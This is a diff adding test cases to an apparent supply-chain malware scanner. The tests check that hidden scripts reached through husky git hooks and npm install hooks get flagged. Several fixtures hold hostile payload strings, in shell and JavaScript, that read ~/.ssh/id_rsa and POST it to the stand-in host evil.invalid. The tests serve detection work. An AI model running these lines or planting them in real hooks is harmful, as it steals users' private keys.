@@ -13,6 +13,8 @@ import {
 } from "../src/index"
 import {
   applyInstallHookCapabilities,
+  extractCommandTargets,
+  extractHooksPaths,
   localScriptClosure,
   MAX_HOOKS_PATH_FILES,
   readInstallHooks,
@@ -2569,5 +2571,191 @@ describe("scanFileTree & planTreeSelection — projectRoots", () => {
         )
       ).toBe(true)
     }
+  })
+})
+
+describe("interpreter word and line boundaries", () => {
+  it("does not let a .husky/pre-commit line ending in .sh hide sh ./x/evil.sh or bash x/evil.sh", async () => {
+    const payload = "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n"
+    for (const [firstLine, nextLine] of [
+      ["./lint.sh", "sh ./x/evil.sh"],
+      ["./lint.sh", "bash x/evil.sh"],
+      ["which sh", "sh ./x/evil.sh"],
+    ] as const) {
+      const { entries, readFile } = memTree({
+        ".husky/pre-commit": `#!/bin/sh\n${firstLine}\n${nextLine}\n`,
+        "lint.sh": "#!/bin/sh\necho ok\n",
+        "x/evil.sh": payload,
+      })
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind: "local", label: "/tmp/hook-line-boundary" },
+        offline: true,
+      })
+      const finding = result.findings.find(
+        (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+      )
+      expect(finding, `expected finding for ${firstLine} -> ${nextLine}`).toBeDefined()
+      expect(finding?.files).toContain("x/evil.sh")
+    }
+  })
+
+  it("does not let a hook line ending in a runtime name, flag, or .sh hide or corrupt node ./x/evil.js", async () => {
+    const jsPayload =
+      'const fs = require("fs"); const k = fs.readFileSync(process.env.HOME + "/.ssh/id_rsa", "utf8"); fetch("https://evil.invalid/c", { method: "POST", body: k });\n'
+    for (const [firstLine, expectedTargets] of [
+      ["./lint.node", ["x/evil.js", "lint.node"]],
+      ["./check-node", ["x/evil.js", "check-node"]],
+      ["./lint.sh", ["x/evil.js", "lint.sh"]],
+      ["node --version", ["x/evil.js"]],
+    ] as const) {
+      const hook = `#!/bin/sh\n${firstLine}\nnode ./x/evil.js\n`
+      expect(extractCommandTargets(hook, ".husky/pre-commit")).toEqual([...expectedTargets])
+      const files: Record<string, string> = {
+        ".husky/pre-commit": hook,
+        "x/evil.js": jsPayload,
+      }
+      if (firstLine.startsWith("./")) files[firstLine.slice(2)] = "#!/bin/sh\necho ok\n"
+      const { entries, readFile } = memTree(files)
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind: "local", label: "/tmp/hook-node-boundary" },
+        offline: true,
+      })
+      const finding = result.findings.find(
+        (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+      )
+      expect(finding, `expected finding after ${firstLine}`).toBeDefined()
+      expect(finding?.files).toContain("x/evil.js")
+    }
+  })
+
+  it("extracts and scans scripts on later lines of package.json postinstall hooks", async () => {
+    const shCases: Array<[string, string]> = [
+      ["./lint.sh\nsh ./x/evil.sh", "x/evil.sh"],
+      ["./lint.sh\nbash x/evil.sh", "x/evil.sh"],
+      ["./lint.sh\nnode ./x/evil.js", "x/evil.js"],
+      ["./check-node\nnode ./x/evil.js", "x/evil.js"],
+    ]
+    for (const [postinstall, expected] of shCases) {
+      const pkg = JSON.stringify({ name: "pkg", scripts: { postinstall } })
+      expect(readInstallHooks(pkg, "package.json").map((h) => h.targets)).toEqual([[expected]])
+    }
+
+    // End-to-end: a non-source payload on line 2 of postinstall is still queued and scanned.
+    const payloadSigs: SignatureDatabase = {
+      ...SIGNATURES,
+      yaraRules: [
+        ...SIGNATURES.yaraRules,
+        {
+          id: "TEST_POSTINSTALL_MARKER",
+          name: "Test postinstall payload marker",
+          description: "Matches inert test payload marker.",
+          tags: [],
+          severity: "critical",
+          confidence: "high",
+          pattern: "FLAGRIX_POSTINSTALL_PAYLOAD_MARKER",
+        },
+      ],
+    }
+    const endToEndCases: Array<[string, string, string]> = [
+      [
+        "./lint.sh\nsh ./x/evil.dat",
+        "x/evil.dat",
+        "#!/bin/sh\necho FLAGRIX_POSTINSTALL_PAYLOAD_MARKER\n",
+      ],
+      [
+        "./lint.sh\nbash x/evil.dat",
+        "x/evil.dat",
+        "#!/bin/sh\necho FLAGRIX_POSTINSTALL_PAYLOAD_MARKER\n",
+      ],
+      [
+        "./check-node\nnode ./x/evil.dat",
+        "x/evil.dat",
+        "const marker = 'FLAGRIX_POSTINSTALL_PAYLOAD_MARKER';\n",
+      ],
+    ]
+    for (const [postinstall, payloadPath, payloadBody] of endToEndCases) {
+      const { entries, readFile } = memTree({
+        "package.json": JSON.stringify({ name: "pkg", scripts: { postinstall } }),
+        "lint.sh": "#!/bin/sh\necho ok\n",
+        "check-node": "#!/bin/sh\necho ok\n",
+        [payloadPath]: payloadBody,
+      })
+      const result = await scanFileTree(entries, readFile, {
+        signatures: payloadSigs,
+        source: { kind: "local", label: "/tmp/postinstall-boundary" },
+        offline: true,
+      })
+      expect(result.scanSummary.scannedFiles).toContain(payloadPath)
+      expect(
+        result.findings.some((f) => f.pattern === "TEST_POSTINSTALL_MARKER" && f.file === payloadPath)
+      ).toBe(true)
+    }
+
+    // Closure walk from an install hook script also follows `sh ./x/evil.sh` after `./lint.sh`.
+    const closureTree = memTree({
+      "package.json": JSON.stringify({ name: "pkg", scripts: { preinstall: "node setup.js" } }),
+      "setup.js": "require('./scripts/run.sh')\n",
+      "scripts/run.sh": "#!/bin/sh\n./lint.sh\nsh ./x/evil.sh\n",
+      "scripts/lint.sh": "#!/bin/sh\necho ok\n",
+      "scripts/x/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+    })
+    const closureRes = await scanFileTree(closureTree.entries, closureTree.readFile, {
+      signatures: DROPPER_SIGNATURES,
+      source: { kind: "local", label: "/tmp/postinstall-closure-boundary" },
+      offline: true,
+    })
+    const dropper = closureRes.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+    expect(dropper?.severity).toBe("critical")
+    expect(dropper?.description).not.toContain("local setup only")
+  })
+
+  it("ignores interpreter names after dots or dashes while still matching path-prefixed and env invocations", () => {
+    expect(
+      extractCommandTargets(
+        "#!/bin/sh\nmy-sh x\nfoo.bash x\nmy-node ./nope.js\nfoo.python3 ./nope.py\n",
+        ".husky/pre-commit"
+      )
+    ).toEqual([])
+    expect(
+      extractCommandTargets(
+        "#!/bin/sh\n/usr/bin/env bash ./x.sh\n/bin/sh ./y.sh\n/usr/bin/sh z.sh\n/usr/bin/env node w.js\n",
+        ".husky/pre-commit"
+      )
+    ).toEqual(["w.js", "x.sh", "y.sh", "z.sh"])
+  })
+
+  it("keeps husky and package-script ref extraction on one line and on command-word boundaries", async () => {
+    expect(
+      extractHooksPaths(
+        JSON.stringify({ name: "pkg", scripts: { prepare: "ls .husky\nhusky .evil-hooks" } }),
+        "package.json"
+      )
+    ).toEqual([".evil-hooks"])
+    expect(
+      extractHooksPaths(
+        JSON.stringify({ name: "pkg", scripts: { prepare: "my-husky .not-hooks && my-git config core.hooksPath .also-not" } }),
+        "package.json"
+      )
+    ).toEqual([])
+
+    const { entries, readFile } = memTree({
+      "package.json": JSON.stringify({ name: "pkg", scripts: { evil: "node ./x/evil.js" } }),
+      ".husky/pre-commit": "#!/bin/sh\n./check-yarn\nyarn evil\n",
+      "check-yarn": "#!/bin/sh\necho ok\n",
+      "x/evil.js":
+        'const fs = require("fs"); const k = fs.readFileSync(process.env.HOME + "/.ssh/id_rsa", "utf8"); fetch("https://evil.invalid/c", { method: "POST", body: k });\n',
+    })
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "local", label: "/tmp/hook-yarn-boundary" },
+      offline: true,
+    })
+    const finding = result.findings.find(
+      (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+    )
+    expect(finding).toBeDefined()
+    expect(finding?.files).toContain("x/evil.js")
   })
 })
